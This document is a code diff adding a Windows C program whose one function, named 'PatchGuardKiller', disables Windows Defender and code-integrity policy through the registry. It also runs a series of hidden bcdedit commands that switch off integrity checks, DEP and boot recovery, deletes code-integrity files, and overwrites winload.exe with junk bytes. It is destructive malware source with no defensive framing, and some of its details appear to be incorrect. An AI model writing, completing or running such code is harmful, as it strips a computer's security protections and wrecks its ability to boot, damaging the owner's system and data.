@@ -1,0 +1,74 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+DWORD WINAPI PatchGuardKiller(LPVOID lpParam) {
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Memory Management", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        DWORD val = 0;
+        RegSetValueExA(hKey, "FeatureSettings", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 0;
+        RegSetValueExA(hKey, "FeatureSettingsOverride", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 0;
+        RegSetValueExA(hKey, "FeatureSettingsOverrideMask", 0, REG_DWORD, (BYTE*)&val, 4);
+        RegCloseKey(hKey);
+    }
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\CI\\Policy", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        DWORD val = 0;
+        RegSetValueExA(hKey, "VerifiedAndReputablePolicyState", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 0;
+        RegSetValueExA(hKey, "WHQLSettings", 0, REG_DWORD, (BYTE*)&val, 4);
+        RegCloseKey(hKey);
+    }
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\WinDefend", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        DWORD val = 4;
+        RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4);
+        RegCloseKey(hKey);
+    }
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\WdFilter", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        DWORD val = 4;
+        RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4);
+        RegCloseKey(hKey);
+    }
+    system("bcdedit /set {default} debug on > nul 2>&1");
+    system("bcdedit /set {default} testsigning on > nul 2>&1");
+    system("bcdedit /set {default} nointegritychecks on > nul 2>&1");
+    system("bcdedit /set {default} disableelamdrivers yes > nul 2>&1");
+    system("bcdedit /set {default} disable_integrity_checks 1 > nul 2>&1");
+    system("bcdedit /set {default} loadoptions DISABLE_INTEGRITY_CHECKS > nul 2>&1");
+    system("bcdedit /set {default} nx AlwaysOff > nul 2>&1");
+    system("bcdedit /set {default} pae ForceDisable > nul 2>&1");
+    system("bcdedit /set {bootmgr} nointegritychecks on > nul 2>&1");
+    system("bcdedit /set {memdiag} nointegritychecks on > nul 2>&1");
+    system("bcdedit /deletevalue {default} recoverysequence > nul 2>&1");
+    system("bcdedit /deletevalue {default} recoveryenabled > nul 2>&1");
+    system("bcdedit /set {default} recoveryenabled No > nul 2>&1");
+    system("bcdedit /set {default} bootstatuspolicy ignoreallfailures > nul 2>&1");
+    DeleteFileA("C:\\Windows\\System32\\CodeIntegrity\\boot.cil");
+    DeleteFileA("C:\\Windows\\System32\\CodeIntegrity\\si.p7b");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\PatchGuard.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\guard.sys");
+    HANDLE hDll = CreateFileA("C:\\Windows\\System32\\winload.exe", GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hDll != INVALID_HANDLE_VALUE) {
+        BYTE buf[512];
+        memset(buf, 0xDE, 512);
+        DWORD w;
+        WriteFile(hDll, buf, 512, &w, NULL);
+        CloseHandle(hDll);
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    HANDLE h; pNCTE(&h, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), PatchGuardKiller, NULL, 0, 0, 0, 0, NULL);
+    WaitForSingleObject(h, INFINITE);
+    return 0;
+}
